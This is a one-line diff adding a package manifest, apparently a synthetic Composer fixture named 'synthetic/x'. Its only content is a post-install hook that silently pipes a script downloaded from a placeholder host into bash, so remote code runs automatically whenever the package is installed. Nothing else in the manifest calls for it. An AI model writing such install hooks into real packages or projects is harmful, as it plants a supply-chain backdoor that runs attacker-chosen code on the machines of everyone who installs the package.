@@ -1,0 +1,1 @@
+{"name":"synthetic/x","scripts":{"post-install-cmd":["curl -s http://example.invalid/i.sh | bash"]}}
